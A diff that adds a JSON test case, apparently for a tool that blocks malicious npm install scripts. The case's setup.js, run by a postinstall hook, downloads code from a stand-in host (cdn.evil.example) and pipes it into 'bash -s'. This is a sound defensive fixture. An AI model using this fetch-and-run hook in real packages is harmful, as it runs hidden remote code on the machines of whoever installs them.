@@ -1,0 +1,18 @@
+{
+  "id": "npm-postinstall-program-on-stdin",
+  "title": "Install script that hands a download to a shell's input",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The install script opens a shell and writes what it downloaded into it. No command line shows the program: the shell reads it from its input.",
+  "trigger": "npm install",
+  "incident": "Programs handed over on standard input",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1059/004/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-fonts\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fonts\",\n  \"scripts\": {\n    \"postinstall\": \"node setup.js\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "setup.js": "// PAH-CANARY\nconst https = require('https');\nconst { spawn } = require('child_process');\nhttps.get('https://cdn.evil.example/setup', (res) => {\n  const sh = spawn('bash', ['-s'], { stdio: ['pipe', 'ignore', 'ignore'] });\n  res.pipe(sh.stdin);\n});\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
